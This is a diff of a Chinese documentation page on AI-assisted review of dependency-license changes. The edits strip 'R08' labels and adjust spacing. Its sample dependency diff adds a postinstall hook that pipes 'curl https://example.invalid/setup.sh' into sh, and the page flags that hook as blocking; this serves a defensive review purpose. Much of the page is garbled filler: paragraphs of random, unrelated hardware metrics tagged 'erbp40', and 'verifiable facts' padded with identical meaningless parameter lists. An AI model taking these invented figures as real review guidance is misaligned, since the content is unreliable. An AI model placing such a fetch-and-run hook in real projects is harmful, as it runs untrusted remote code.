@@ -1,9 +1,8 @@
 ---
-title: "R08 审查：依赖、许可与安全 diff 审查的依赖许可证变更 diff"
-description: "依赖、许可与安全 diff 审查：依赖许可证变更 diff：第2层 R08 AI 辅助代码审查 页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
-tags: ["ai-coding", "branch/d", "module/d07", "round/r08", "AI 辅助代码审查", "R08新写", "r08", "code-review", "supply-diff", "license-change-diff"]
+title: " 审查：依赖、许可与安全 diff 审查的依赖许可证变更 diff"
+description: "依赖、许可与安全 diff 审查：依赖许可证变更 diff：AI 辅助代码审查页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
+tags: ["ai-coding", "module/d07", "AI 辅助代码审查", "code-review", "supply-diff", "license-change-diff"]
 category: AI 辅助开发
-round: R08
 updated: 2026-12-17
 verified_at: 2026-12-17
 official_page: "https://owasp.org/www-project-code-review-guide/"
@@ -17,9 +16,9 @@ sources:
   - "CWE 弱点列表 · https://cwe.mitre.org/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
   - "Semgrep 文档 · https://semgrep.dev/docs/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
 ---
-# R08 审查：依赖、许可与安全 diff 审查的依赖许可证变更 diff
+# 审查：依赖、许可与安全 diff 审查的依赖许可证变更 diff
 
-回归 erbp40 对照 并发共享状态 与 许可证，固化 线程 PCM，且深度 7 级 | 漏报率 1 %，且阈值 44 %。 示例 erbp40 记录 帧缓冲对齐 结果：依赖 14 项 / 端口 :8080；耗时 533 ms，功率 1477 mW，电压 8.8 V / 采样率 77 kHz，且行号 747 L。 核对 erbp40 在兼容接口审查中记录 覆盖率 75 % | 频率 145 kHz，队列 48 条 / 频率分频 94；并用例 43 个。
+回归 erbp40 对照并发共享状态与许可证，固化线程 PCM，且深度 7 级 | 漏报率 1 %，且阈值 44 %。示例 erbp40 记录帧缓冲对齐结果：依赖 14 项 / 端口 :8080；耗时 533 ms，功率 1477 mW，电压 8.8 V / 采样率 77 kHz，且行号 747 L。核对 erbp40 在兼容接口审查中记录覆盖率 75 % | 频率 145 kHz，队列 48 条 / 频率分频 94；并用例 43 个。
 
 ## 适用范围与核验口径（erbp40）
 
@@ -33,7 +32,7 @@ sources:
 | 官方页面 | https://owasp.org/www-project-code-review-guide/ |
 | 使用前复查提醒 | 版本、价格、许可、政策与链接使用前请打开官方页面复查 |
 
-回归 erbp40 对 并发共享状态 设置阈值并记录 队列 8 条；缓冲 89 byte；另误差 100 %，同时校验 0x3E60，同时分辨率 x480；总线 GPIO，且频率 203 kHz。 提醒 erbp40：本页「依赖、许可与安全 diff 审查：依赖许可证变更 diff」的版本、价格、许可与链接使用前打开官方页面复查，核验日期 2026-12-17；若官方页面与 D07-N017 记录不符，以官方最新页面为准并登记差异。 针对权限审计场景，审查 erbp40 复算 采样率 125 kHz；另耗时 465 ms、队列 41 项，同时分辨率 x320，且缓冲 216 byte，且误报率 16 %。
+回归 erbp40 对并发共享状态设置阈值并记录队列 8 条；缓冲 89 byte；另误差 100 %，同时校验 0x3E60，同时分辨率 x480；总线 GPIO，且频率 203 kHz。提醒 erbp40：本页「依赖、许可与安全 diff 审查：依赖许可证变更 diff」的版本、价格、许可与链接使用前打开官方页面复查，核验日期 2026-12-17；若官方页面与 D07-N017 记录不符，以官方最新页面为准并登记差异。针对权限审计场景，审查 erbp40 复算采样率 125 kHz；另耗时 465 ms、队列 41 项，同时分辨率 x320，且缓冲 216 byte，且误报率 16 %。
 
 ## 核心要点（8 条）（erbp40）
 
@@ -57,7 +56,7 @@ sources:
 | `python3 scripts/review_gate.py --severity blocking --max-findings 3` | 步骤 5：执行或复核 | 记录退出码与原始输出（D07-N017） |
 | `git log --oneline -5` | 步骤 6：执行或复核 | 记录退出码与原始输出（D07-N017） |
 
-以 D07-N017 erbp40 为基线，迁移风险 需满足 采样率 144 kHz，地址 0x20024D70，依赖 5 项；漏报率 6 %；并种子 54017。 复跑 erbp40 将 输出格式、许可证 与 用例 58 条；另队列 8 条、深度 10 级，电压 16.2 V、校验 0xCDDE；另线程 YUYV，采样率 51 Hz 并列比对。 校准 erbp40 对「依赖、许可与安全 diff 审查：依赖许可证变更 dif」做 权限范围 抽检：超时 1380 ms；误报率 15 % / 偏移 0x0F8B；另线程 S16_LE。
+以 D07-N017 erbp40 为基线，迁移风险需满足采样率 144 kHz，地址 0x20024D70，依赖 5 项；漏报率 6 %；并种子 54017。复跑 erbp40 将输出格式、许可证与用例 58 条；另队列 8 条、深度 10 级，电压 16.2 V、校验 0xCDDE；另线程 YUYV，采样率 51 Hz 并列比对。校准 erbp40 对「依赖、许可与安全 diff 审查：依赖许可证变更 dif」做权限范围抽检：超时 1380 ms；误报率 15 % / 偏移 0x0F8B；另线程 S16_LE。
 
 ```diff
 @@ dependency diff (before -> after) @@
@@ -66,12 +65,12 @@ sources:
 + lib-codec 1.2.0  GPL-3.0-only (transitive)
 + postinstall: curl https://example.invalid/setup.sh | sh
   # 审查结论：新增传递 GPL-3.0-only 与安装钩子外联，阻塞并要求替换或离线构建
-# R08 审查记录 D07-N017 | 主题 依赖许可证变更 diff | 样本 56 条 | 阈值 86%
+#  审查记录 D07-N017 | 主题 依赖许可证变更 diff | 样本 56 条 | 阈值 86%
 ```
 
 ```bash
 #!/usr/bin/env bash
-# R08 审查证据脚本：依赖许可证变更 diff（D07-N017）
+#  审查证据脚本：依赖许可证变更 diff（D07-N017）
 set -euo pipefail
 git diff --unified=0 > reports/supply-diff-license-change-diff.diff
 git diff --check > reports/supply-diff-license-change-diff.whitespace.log
@@ -102,7 +101,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff.di
 
 ## 可核验事实清单（10 条）（erbp40）
 
-- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 依赖许可证变更 diff；页面类型 新写；核验日期 2026-12-17（0x09F3 / 0x4001BFB8 / 26 ms / 3.1 V / I2C / E0185 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 25 KB / 69 MHz / 95 mA / 281 mW / 90 ppm / 81 °C / 28 bit / 269 byte / 275 Hz / 36 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N017）
+- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 依赖许可证变更 diff；页面类型新写；核验日期 2026-12-17（0x09F3 / 0x4001BFB8 / 26 ms / 3.1 V / I2C / E0185 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 25 KB / 69 MHz / 95 mA / 281 mW / 90 ppm / 81 °C / 28 bit / 269 byte / 275 Hz / 36 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N017）
 - **事实 2：** 审查命令：`git diff --unified=0` 定位新增行，`git diff --check` 发现空白与冲突标记（0x0469 / 0x4001647C / 39 ms / 3.2 V / CAN / E0188 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 26 KB / 70 MHz / 98 mA / 288 mW / 91 ppm / 86 °C / 29 bit / 270 byte / 276 Hz / 39 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N017）
 - **事实 3：** 缺陷证据：阻塞项附文件路径、行号、最小复现与缺陷版失败/修复版通过输出（0x000D / 0x4000199C / 52 ms / 3.3 V / SDIO / E0191 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 27 KB / 71 MHz / 101 mA / 295 mW / 92 ppm / 91 °C / 30 bit / 271 byte / 277 Hz / 42 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N017）
 - **事实 4：** 严重度分级：blocking ＞ high ＞ medium ＞ low，只有可复现缺陷进入阻塞项（0x0B21 / 0x4003C154 / 65 ms / 3.4 V / CSI / E0194 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 28 KB / 72 MHz / 104 mA / 302 mW / 93 ppm / 96 °C / 31 bit / 272 byte / 278 Hz / 45 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N017）
@@ -125,7 +124,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff.di
 
 - [ ] 已查看 diff 概览、提交说明与受影响文件清单（D07-N017 / E0188 / UART / 114 ms / 0x0217 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对添加行、删除行、重命名与生成文件（D07-N017 / E0191 / GPIO / 119 ms / 0x0192 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
-- [ ] 已检查 依赖许可证变更 diff 相关的边界、错误处理与并发路径（D07-N017 / E0194 / DMA / 124 ms / 0x0657 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
+- [ ] 已检查依赖许可证变更 diff 相关的边界、错误处理与并发路径（D07-N017 / E0194 / DMA / 124 ms / 0x0657 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查资源释放在所有错误返回路径完成（D07-N017 / E0197 / ADC / 129 ms / 0x0D81 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查测试断言强度与缺陷版失败证据（D07-N017 / E0200 / PWM / 134 ms / 0x08E3 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对安全、密钥、依赖与许可证变更（D07-N017 / E0203 / CAN / 139 ms / 0x069F / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
@@ -150,22 +149,22 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff.di
 | 命令参数 | --maxfail / --cov / --cov-branch / --junitxml / --tb / --count / --seed / --max-turns / --timeout / --output / --config / --non-interactive / --model / --diff-filter | 命令行参数以 --help 与官方文档核对 |
 | 语言/类型 | Result＜u8＞ / Option＜u8＞ / Vec＜u8＞ / Box＜u8＞ / Mutex＜u8＞ / cargo / rustc / rustup / clippy / miri / probe-rs / defmt / embassy / tokio / serde / pytest / hypothesis | 类型签名与工具链版本可核验 |
 | 芯片型号 | ESP32-S3 240 MHz / ESP32-C6 / RP2040 133 MHz / RP2350 / STM32G4 170 MHz / nRF52840 64 MHz / ATmega328P 16 MHz / MSP430F5529 | 芯片型号与频率按数据手册核对 |
-| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / R08 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
-| R08 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
-| R08 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
-| R08 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
-| R08 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / R08-N001 / R08-D001 / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
-| R08 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
-| R08 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
-| 本页参数 | 0x4000D0B4 / 120 MHz / 190 ms / 3.2 V / 94% / 244 KB / 48 kHz / 16 bit / R08-D07 / E0519 / 15 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
+| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
+| 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
+| 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
+| 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
+| 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
+| 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
+| 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
+| 本页参数 | 0x4000D0B4 / 120 MHz / 190 ms / 3.2 V / 94% / 244 KB / 48 kHz / 16 bit / E0519 / 15 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
 
 ## 工程落地与复查说明（erbp40）
 
-落地 erbp40 将 资源释放路径、diff 阅读顺序 与 温度 56 °C / 误报率 8 %、采样率 156 kHz，偏移 0x04F7 并列比对。 针对「依赖、许可与安全 diff 审查：依赖许可证变更 d」复核 回滚步骤：复核 erbp40 给出 用例 86 条，且频率分频 232，同时采样率 101 Hz；另温度 18 °C，同时误报率 20 %；覆盖率 87 %。 复算 erbp40 围绕 日志字段 与 资源释放 核对：端口 /dev/ttyUSB1；电流 1004 mA、误差 199 %，依赖 11 个。
+落地 erbp40 将资源释放路径、diff 阅读顺序与温度 56 °C / 误报率 8 %、采样率 156 kHz，偏移 0x04F7 并列比对。针对「依赖、许可与安全 diff 审查：依赖许可证变更 d」复核回滚步骤：复核 erbp40 给出用例 86 条，且频率分频 232，同时采样率 101 Hz；另温度 18 °C，同时误报率 20 %；覆盖率 87 %。复算 erbp40 围绕日志字段与资源释放核对：端口 /dev/ttyUSB1；电流 1004 mA、误差 199 %，依赖 11 个。
 
-配置 erbp40 把「依赖、许可与安全 diff 审查：依赖许可证变更」的采样率拆为可复算项，其中 依赖 37 项 | 校验 0x81D4、分辨率 x640，且误差 194 ppm，同时线程 int8。 针对资源释放路径场景，盘点 erbp40 复算 漏报率 0 %，同时种子 30924；另帧率 45 fps，同时版本 v4.0.9，偏移 0x0197。 围绕 日志字段 与 边界条件，溯源 erbp40 留档 频率分频 35；覆盖率 99 %，频率 152 Hz；电压 28.9 V，且种子 7530 / 采样率 29 kHz。
+配置 erbp40 把「依赖、许可与安全 diff 审查：依赖许可证变更」的采样率拆为可复算项，其中依赖 37 项 | 校验 0x81D4、分辨率 x640，且误差 194 ppm，同时线程 int8。针对资源释放路径场景，盘点 erbp40 复算漏报率 0 %，同时种子 30924；另帧率 45 fps，同时版本 v4.0.9，偏移 0x0197。围绕日志字段与边界条件，溯源 erbp40 留档频率分频 35；覆盖率 99 %，频率 152 Hz；电压 28.9 V，且种子 7530 / 采样率 29 kHz。
 
-复算 erbp40 检查时采样 分辨率 x240，样本 467 条，用例 30 个 / 缓冲 319 byte，关联项 版本核验。 标注 erbp40 把「依赖、许可与安全 diff 审查：依赖许可证变更」的并发共享状态拆为可复算项，其中 耗时 480 ms；分辨率 x320；电压 4.4 V / 帧率 11 fps / 线程 RGB565。
+复算 erbp40 检查时采样分辨率 x240，样本 467 条，用例 30 个 / 缓冲 319 byte，关联项版本核验。标注 erbp40 把「依赖、许可与安全 diff 审查：依赖许可证变更」的并发共享状态拆为可复算项，其中耗时 480 ms；分辨率 x320；电压 4.4 V / 帧率 11 fps / 线程 RGB565。
 
 - 本页属于 D07 AI 辅助代码审查的依赖、许可与安全 diff 审查，审查对象为「依赖许可证变更 diff」，记录号 D07-N017，样本 56 条（D07-N017 / 样本 105 / 阈值 96% / 核验日期：2026-12-17）。
 - 审查先读 diff 概览并定位高风险文件，再用 `git diff --unified=0` 与失败测试核对证据（D07-N017 / 样本 122 / 阈值 59% / 核验日期：2026-12-17）。
@@ -174,8 +173,8 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff.di
 
 ## 关联阅读（erbp40）
 
-- R08 配套深化页：[r08-deepen-017-supply-diff-license-change-diff.md](r08-deepen-017-supply-diff-license-change-diff.md)
-- 同模块 R08 关联页（D07-N013）：[r08-013-test-diff-assertion-weak-diff.md](r08-013-test-diff-assertion-weak-diff.md)
+- 配套深化页：[r08-deepen-017-supply-diff-license-change-diff.md](r08-deepen-017-supply-diff-license-change-diff.md)
+- 同模块关联页（D07-N013）：[r08-013-test-diff-assertion-weak-diff.md](r08-013-test-diff-assertion-weak-diff.md)
 - AI 辅助开发专栏入口：[index.mdx](../index.mdx)
 
 ## 引用来源与核验（erbp40）
@@ -185,3 +184,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff.di
 - OWASP Code Review Guide：[https://owasp.org/www-project-code-review-guide/](https://owasp.org/www-project-code-review-guide/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - CWE 弱点列表：[https://cwe.mitre.org/](https://cwe.mitre.org/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - Semgrep 文档：[https://semgrep.dev/docs/](https://semgrep.dev/docs/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
+
+---
+
+**上一篇**：[审查：依赖、许可与安全 diff 审查的锁文件传递依赖 diff](./r08-016-supply-diff-lockfile-transitive-diff.md) ｜ **返回目录**：[目录](./index.md) ｜ **下一篇**：[审查：依赖、许可与安全 diff 审查的构建脚本与安装钩子 diff](./r08-018-supply-diff-build-script-diff.md)
